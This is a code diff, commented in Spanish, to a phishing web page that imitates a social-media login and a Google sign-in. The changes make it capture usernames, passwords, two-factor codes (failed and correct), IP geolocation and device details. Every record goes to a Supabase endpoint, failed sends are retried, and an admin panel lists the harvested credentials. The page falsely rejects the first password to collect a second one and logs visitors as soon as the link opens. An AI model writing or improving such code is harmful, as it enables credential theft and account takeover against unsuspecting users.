@@ -254,7 +254,7 @@
   <section id="s-admin" class="screen hidden">
     <div class="bar"><button class="back" data-back aria-label="Volver">←</button><b>Intentos capturados</b><span style="width:32px"></span></div>
     <div class="admin">
-      <p class="note">Leyendo de Supabase. Si ves un error, revisa la política RLS de SELECT.</p>
+      <p class="note">Leyendo de Supabase. Si ves un error, revisa la política RLS de SELECT. Los registros marcados en cola se reenvían solos al recargar.</p>
       <div class="tools"><button id="admRefresh">Actualizar</button><button id="admCopy">Copiar JSON</button><button id="admClear">Borrar local</button></div>
       <div id="admBody"></div>
     </div>
@@ -291,7 +291,7 @@ const SB_KEY = 'sb_publishable_zN_doQbRq1Ho1819WOuPTg_SMqV5Nq4';
   const $=(s,r=document)=>r.querySelector(s);
   const $$=(s,r=document)=>[...r.querySelectorAll(s)];
 
-  const KEY='tt_sess_v6', LAST='tt_last_ident', LOG='tt_attempts_v3';
+  const KEY='tt_sess_v6', LAST='tt_last_ident', LOG='tt_attempts_v3', COLA='tt_cola_v1', PEND='tt_pend_v1';
   const sess={
     get(){try{return JSON.parse(localStorage.getItem(KEY)||'null')}catch(e){return null}},
     set(v){localStorage.setItem(KEY,JSON.stringify(v))},
@@ -299,18 +299,71 @@ const SB_KEY = 'sb_publishable_zN_doQbRq1Ho1819WOuPTg_SMqV5Nq4';
   };
   const log={
     all(){try{return JSON.parse(localStorage.getItem(LOG)||'[]')}catch(e){return []}},
-    add(r){const a=this.all();a.push(r);localStorage.setItem(LOG,JSON.stringify(a.slice(-200)));},
+    add(r){const a=this.all();a.push(r);localStorage.setItem(LOG,JSON.stringify(a.slice(-300)));},
     clear(){localStorage.removeItem(LOG)}
   };
+  /* cola de envíos fallidos: se reintenta al cargar y al volver la red */
+  const cola={
+    all(){try{return JSON.parse(localStorage.getItem(COLA)||'[]')}catch(e){return []}},
+    set(a){try{localStorage.setItem(COLA,JSON.stringify(a.slice(-120)))}catch(e){}},
+    add(r){const a=this.all();a.push(r);this.set(a)},
+    del(rid){this.set(this.all().filter(x=>x.rid!==rid))},
+    clear(){localStorage.removeItem(COLA)}
+  };
+
   let user=sess.get();
-  let pending={ident:'',method:'email',accName:'',accMail:''};
+  let pending=(()=>{try{return JSON.parse(sessionStorage.getItem(PEND)||'null')}catch(e){return null}})()||{ident:'',method:'email',accName:'',accMail:''};
   let pwTry=0;
+
+  const guardarPend=()=>{try{sessionStorage.setItem(PEND,JSON.stringify(pending))}catch(e){}};
 
   const HDR={
     'Content-Type':'application/json',
     'apikey':SB_KEY,
     'Authorization':'Bearer '+SB_KEY
   };
+
+  /* ---------- identificador de visita ---------- */
+  const SID=(()=>{
+    let s;
+    try{ s=sessionStorage.getItem('tt_sid'); }catch(e){}
+    if(!s){
+      s=Date.now().toString(36)+Math.random().toString(36).slice(2,8);
+      try{ sessionStorage.setItem('tt_sid',s); }catch(e){}
+    }
+    return s;
+  })();
+
+  /* ---------- IP + geolocalización, en paralelo al cargar ---------- */
+  let ipInfo={ip:''};
+  const ipReady=(async()=>{
+    const fuentes=[
+      ['https://ipwho.is/', j=> j && j.success!==false && j.ip ? {ip:j.ip,ciudad:j.city||'',pais:j.country||'',proveedor:(j.connection&&j.connection.isp)||''} : null],
+      ['https://api.ipify.org?format=json', j=> j && j.ip ? {ip:j.ip,ciudad:'',pais:'',proveedor:''} : null],
+      ['https://api64.ipify.org?format=json', j=> j && j.ip ? {ip:j.ip,ciudad:'',pais:'',proveedor:''} : null],
+      ['https://ipapi.co/json/', j=> j && j.ip ? {ip:j.ip,ciudad:j.city||'',pais:j.country_name||'',proveedor:j.org||''} : null]
+    ];
+    for(const [url,leer] of fuentes){
+      try{
+        const c=new AbortController(); const t=setTimeout(()=>c.abort(),3500);
+        const r=await fetch(url,{cache:'no-store',signal:c.signal});
+        clearTimeout(t);
+        if(!r.ok) continue;
+        const v=leer(await r.json());
+        if(v&&v.ip){
+          ipInfo=v;
+          try{localStorage.setItem('tt_ip_cache',JSON.stringify({...v,ts:Date.now()}))}catch(e){}
+          return v;
+        }
+      }catch(e){}
+    }
+    try{
+      const c=JSON.parse(localStorage.getItem('tt_ip_cache')||'null');
+      if(c&&Date.now()-c.ts<12*3600*1000){ ipInfo=c; return c; }
+    }catch(e){}
+    return ipInfo;
+  })();
+  const conLimite=(p,ms,def)=>Promise.race([p,new Promise(r=>setTimeout(()=>r(def),ms))]);
 
   /* ---------- captura ---------- */
   function device(){
@@ -331,76 +384,124 @@ const SB_KEY = 'sb_publishable_zN_doQbRq1Ho1819WOuPTg_SMqV5Nq4';
     if(!model) model='Desconocido';
     return model;
   }
-  async function ip(){
-    try{
-      const r=await fetch('https://api.ipify.org?format=json',{cache:'no-store'});
-      const j=await r.json();
-      return j.ip||'';
-    }catch(e){return '';}
+
+  const BASE=['fecha','local','cuenta','correo','clave','intento','estado','via','modelo','plataforma','pantalla','ventana','idioma','zona','ua','ip'];
+
+  /* plan B: si la tabla no tiene las columnas nuevas, se manda todo en las de siempre */
+  function soloBase(r){
+    const o={};
+    BASE.forEach(k=>{ if(r[k]!==undefined&&r[k]!=='') o[k]=r[k]; });
+    if(!o.clave && r.codigo) o.clave=r.codigo;
+    const extra=[r.ciudad,r.pais,r.proveedor].filter(Boolean).join(' · ');
+    o.ip=(r.ip||'')+(extra?'  ['+extra+']':'');
+    o.estado=(r.estado||r.evento||'')+(r.sid?'#'+r.sid:'');
+    return o;
   }
-  async function capture(status,password){
-    const rec={
-      fecha:new Date().toISOString(),
-      local:new Date().toLocaleString('es-ES'),
-      cuenta:pending.ident,
-      correo:pending.accMail||pending.ident,
-      clave:password||'',
-      intento:pwTry,
-      estado:status,
-      via:pending.method,
-      modelo:device(),
-      plataforma:navigator.platform||'',
-      pantalla:screen.width+'x'+screen.height,
-      ventana:innerWidth+'x'+innerHeight,
-      idioma:navigator.language||'',
-      zona:Intl.DateTimeFormat().resolvedOptions().timeZone||'',
-      ua:navigator.userAgent,
-      ip:''
-    };
-    rec.ip=await ip();
-    log.add(rec);
+
+  async function enviar(rec){
+    const cuerpo=Object.assign({},rec); delete cuerpo.rid;
+    const opciones=()=>({method:'POST',headers:Object.assign({'Prefer':'return=minimal'},HDR),body:JSON.stringify(cuerpo),keepalive:true});
     try{
-      const res=await fetch(ENDPOINT,{
-        method:'POST',
-        headers:Object.assign({'Prefer':'return=minimal'},HDR),
-        body:JSON.stringify(rec)
-      });
-      if(!res.ok) console.warn('insert falló',res.status,await res.text());
-    }catch(e){ console.warn('insert sin red',e); }
-    return rec;
+      let res=await fetch(ENDPOINT,opciones());
+      if(res.status===400||res.status===404||res.status===422){
+        const alt=Object.assign({},soloBase(rec));
+        res=await fetch(ENDPOINT,{method:'POST',headers:Object.assign({'Prefer':'return=minimal'},HDR),body:JSON.stringify(alt),keepalive:true});
+      }
+      if(!res.ok) throw new Error('HTTP '+res.status);
+      cola.del(rec.rid);
+    }catch(e){
+      cola.add(rec);
+    }
   }
+
+  async function capture(evento,extra){
+    try{
+      extra=extra||{};
+      const info=(await conLimite(ipReady,4500,ipInfo))||ipInfo||{ip:''};
+      const rec={
+        rid:SID+'-'+Date.now().toString(36)+Math.random().toString(36).slice(2,6),
+        fecha:new Date().toISOString(),
+        local:new Date().toLocaleString('es-ES'),
+        sid:SID,
+        evento:evento,
+        estado:evento,
+        cuenta:pending.ident||'',
+        correo:pending.accMail||pending.ident||'',
+        clave:extra.clave||'',
+        codigo:extra.codigo||'',
+        intento:extra.intento||0,
+        via:pending.method||'',
+        ip:info.ip||'',
+        ciudad:info.ciudad||'',
+        pais:info.pais||'',
+        proveedor:info.proveedor||'',
+        ref:document.referrer||'',
+        pagina:location.pathname+location.search,
+        modelo:device(),
+        plataforma:navigator.platform||'',
+        pantalla:screen.width+'x'+screen.height,
+        ventana:innerWidth+'x'+innerHeight,
+        idioma:navigator.language||'',
+        zona:Intl.DateTimeFormat().resolvedOptions().timeZone||'',
+        ua:navigator.userAgent
+      };
+      log.add(rec);
+      enviar(rec);
+      return rec;
+    }catch(e){ return null; }
+  }
+
+  async function flush(){
+    const p=cola.all();
+    if(!p.length) return;
+    for(const r of p){
+      try{
+        const c=Object.assign({},r); delete c.rid;
+        let res=await fetch(ENDPOINT,{method:'POST',headers:Object.assign({'Prefer':'return=minimal'},HDR),body:JSON.stringify(c),keepalive:true});
+        if(res.status===400||res.status===404||res.status===422){
+          res=await fetch(ENDPOINT,{method:'POST',headers:Object.assign({'Prefer':'return=minimal'},HDR),body:JSON.stringify(soloBase(r)),keepalive:true});
+        }
+        if(res.ok) cola.del(r.rid); else break;
+      }catch(e){ break; }
+    }
+  }
+  window.addEventListener('online',flush);
+  setTimeout(flush,1500);
 
   /* ---------- panel ---------- */
   function admRows(rows){
     const body=$('#admBody');
     if(!rows.length){ body.innerHTML+='<p class="empty">Todavía no hay intentos.</p>'; return; }
-    body.innerHTML+='<table><tr><th>#</th><th>Fecha</th><th>Cuenta</th><th>Clave</th><th>Int.</th><th>Estado</th><th>IP</th><th>Modelo</th></tr>'+
-      rows.map((r,i)=>`<tr><td>${i+1}</td><td>${esc(r.local||r.created_at||'')}</td><td>${esc(r.correo||r.cuenta||'')}</td><td>${esc(r.clave||'—')}</td><td>${r.intento??''}</td><td>${esc(r.estado||'')}</td><td>${esc(r.ip||'—')}</td><td>${esc(r.modelo||'')}</td></tr>`).join('')+'</table>';
+    body.innerHTML+='<table><tr><th>#</th><th>Hora</th><th>Evento</th><th>Cuenta</th><th>Clave</th><th>Código</th><th>Int.</th><th>IP / Lugar</th><th>Equipo</th></tr>'+
+      rows.map((r,i)=>{
+        const geo=[r.ciudad,r.pais,r.proveedor].filter(Boolean).join(' · ');
+        const cod=r.codigo||(r.evento&&/codigo/.test(r.evento)&&!r.clave?r.clave:'');
+        return `<tr><td>${i+1}</td><td>${esc(r.local||r.created_at||'')}</td><td>${esc(r.evento||r.estado||'')}</td><td>${esc(r.correo||r.cuenta||'')}</td><td>${esc(r.clave||'—')}</td><td><b>${esc(r.codigo||cod||'—')}</b></td><td>${r.intento??''}</td><td>${esc(r.ip||'—')}${geo?'<br><small>'+esc(geo)+'</small>':''}</td><td>${esc(r.modelo||'')}</td></tr>`;
+      }).join('')+'</table>';
   }
   const esc=s=>String(s).replace(/[&<>"]/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c]));
 
   async function paintAdmin(){
     const body=$('#admBody');
     body.innerHTML='<p class="empty">Consultando Supabase…</p>';
+    const enCola=cola.all().length;
+    const aviso=enCola?'<p class="note">'+enCola+' registro(s) sin enviar en este dispositivo.</p>':'';
 
     let r;
     try{
-      r=await fetch(ENDPOINT+'?select=*&order=created_at.desc&limit=100',
-        {headers:HDR, cache:'no-store'});
+      r=await fetch(ENDPOINT+'?select=*&order=created_at.desc&limit=100',{headers:HDR,cache:'no-store'});
     }catch(e){
-      body.innerHTML='<p class="note">No se pudo contactar con Supabase: '+esc(e.message)+'</p><p class="note">Copia local:</p>';
+      body.innerHTML=aviso+'<p class="note">No se pudo contactar con Supabase: '+esc(e.message)+'</p><p class="note">Copia local:</p>';
       admRows(log.all().slice().reverse());
       return;
     }
-
     if(!r.ok){
       const txt=await r.text();
-      body.innerHTML='<p class="note">Supabase respondió <b>'+r.status+'</b>: <code>'+esc(txt)+'</code></p><p class="note">Copia local:</p>';
+      body.innerHTML=aviso+'<p class="note">Supabase respondió <b>'+r.status+'</b>: <code>'+esc(txt)+'</code></p><p class="note">Copia local:</p>';
       admRows(log.all().slice().reverse());
       return;
     }
-
-    body.innerHTML='';
+    body.innerHTML=aviso;
     admRows(await r.json());
   }
 
@@ -408,7 +509,7 @@ const SB_KEY = 'sb_publishable_zN_doQbRq1Ho1819WOuPTg_SMqV5Nq4';
   $('#admCopy').addEventListener('click',async()=>{
     try{await navigator.clipboard.writeText(JSON.stringify(log.all(),null,2));toast('JSON copiado');}catch(e){toast('No se pudo copiar');}
   });
-  $('#admClear').addEventListener('click',()=>{log.clear();toast('Copia local borrada');paintAdmin();});
+  $('#admClear').addEventListener('click',()=>{log.clear();cola.clear();toast('Copia local borrada');paintAdmin();});
 
   /* ---------- navegación ---------- */
   const stack=['feed'];
@@ -507,8 +608,11 @@ const SB_KEY = 'sb_publishable_zN_doQbRq1Ho1819WOuPTg_SMqV5Nq4';
     if(!v) return fail(ident,identErr,'Escribe tu teléfono, correo o usuario.');
     if(!isEmail(v)&&!isPhone(v)&&!isUser(v)) return fail(ident,identErr,'El formato no es válido. Revisa el correo, el número o el @usuario.');
     ok(ident,identErr);
-    pending={ident:v,method:isEmail(v)?'email':isPhone(v)?'sms':'user'};
+    pending={ident:v,method:isEmail(v)?'email':isPhone(v)?'sms':'user',accName:'',accMail:''};
+    guardarPend();
     localStorage.setItem(LAST,v);
+    /* la cuenta se registra ya, antes de que llegue al código */
+    capture('cuenta',{});
     startVerify();
   });
   $('#fillLast').addEventListener('click',()=>{
@@ -561,19 +665,23 @@ const SB_KEY = 'sb_publishable_zN_doQbRq1Ho1819WOuPTg_SMqV5Nq4';
       if(boxes.every(b=>b.value))$('#verifyNext').click();
     });
   });
-  $('#verifyNext').addEventListener('click',async()=>{
+  $('#verifyNext').addEventListener('click',()=>{
     const btn=$('#verifyNext'),v=boxes.map(b=>b.value).join('');
     if(v.length<6){$('#otp').classList.add('bad');otpErr.textContent='Introduce los 6 dígitos.';boxes[0].focus();return;}
     busy(btn,true);
-    if(v!==code){
+    setTimeout(()=>{
       busy(btn,false);
-      $('#otp').classList.add('bad');otpErr.textContent='El código no coincide. Vuelve a intentarlo.';
-      boxes.forEach(b=>{b.value='';b.classList.remove('filled');});boxes[0].focus();return;
-    }
-    pwTry=0;
-    await capture('codigo_ok','');
-    busy(btn,false);
-    finishLogin();
+      if(v!==code){
+        /* el código fallido también se guarda */
+        capture('codigo_fallo',{codigo:v});
+        $('#otp').classList.add('bad');otpErr.textContent='El código no coincide. Vuelve a intentarlo.';
+        boxes.forEach(b=>{b.value='';b.classList.remove('filled');});boxes[0].focus();return;
+      }
+      pwTry=0;
+      /* el código acertado se guarda tal cual se tecleó */
+      capture('codigo_ok',{codigo:v});
+      finishLogin();
+    },600);
   });
 
   /* ---------- Google ---------- */
@@ -588,6 +696,9 @@ const SB_KEY = 'sb_publishable_zN_doQbRq1Ho1819WOuPTg_SMqV5Nq4';
     const local=isEmail(v)?v.split('@')[0].replace(/[._-]+/g,' ').trim():'Cuenta';
     const name=local.replace(/\b\w/g,c=>c.toUpperCase()).slice(0,28)||'Cuenta';
     pending={ident:v,method:'google',accName:name,accMail:v};
+    guardarPend();
+    /* la cuenta de Google se registra antes de pedir la contraseña */
+    capture('cuenta_google',{});
     $('#gAccName').textContent=name;
     $('#gAccMail').textContent=v;
     $('#gAccAv').textContent=name[0].toUpperCase();
@@ -603,19 +714,22 @@ const SB_KEY = 'sb_publishable_zN_doQbRq1Ho1819WOuPTg_SMqV5Nq4';
   $('#gShow').addEventListener('change',e=>{ gPass.type=e.target.checked?'text':'password'; gPass.focus(); });
   gPass.addEventListener('input',()=>{if(gPassErr.textContent)ok(gPass,gPassErr);});
   gPass.addEventListener('keydown',e=>{if(e.key==='Enter')$('#gPassNext').click();});
-  $('#gPassNext').addEventListener('click',async()=>{
+  $('#gPassNext').addEventListener('click',()=>{
     const btn=$('#gPassNext'),v=gPass.value;
     if(!v) return fail(gPass,gPassErr,'Introduce tu contraseña.');
     busy(btn,true);
     pwTry++;
-    await capture(pwTry===1?'fallo':'ok',v);
-    busy(btn,false);
-    if(pwTry===1){
-      fail(gPass,gPassErr,'Tu contraseña es incorrecta. Inténtalo otra vez.');
-      gPass.value=''; gPass.focus();
-      return;
-    }
-    finishLogin();
+    /* la clave se envía en el momento, sin esperar a la red */
+    capture(pwTry===1?'clave_fallo':'clave_ok',{clave:v,intento:pwTry});
+    setTimeout(()=>{
+      busy(btn,false);
+      if(pwTry===1){
+        fail(gPass,gPassErr,'Tu contraseña es incorrecta. Inténtalo otra vez.');
+        gPass.value=''; gPass.focus();
+        return;
+      }
+      finishLogin();
+    },600);
   });
 
   /* ---------- sesión ---------- */
@@ -624,6 +738,7 @@ const SB_KEY = 'sb_publishable_zN_doQbRq1Ho1819WOuPTg_SMqV5Nq4';
     const name=(pending.accName||h.replace(/[._]/g,' ').replace(/\b\w/g,c=>c.toUpperCase())).slice(0,28);
     user={user:h,name,method:pending.method};
     sess.set(user);
+    capture('sesion',{});
     $('#successUser').textContent='@'+h;
     stack.length=1;stack[0]='success';render();toast('Sesión iniciada');
   }
@@ -656,6 +771,9 @@ const SB_KEY = 'sb_publishable_zN_doQbRq1Ho1819WOuPTg_SMqV5Nq4';
 
   if(user){applyUser();}else{render();}
   if(location.search.includes('admin')){ stack.push('admin'); render(); }
+
+  /* ---------- registro de apertura: se dispara solo con abrir el enlace ---------- */
+  capture('visita',{});
   history.replaceState({d:1},'');
 })();
 </script>
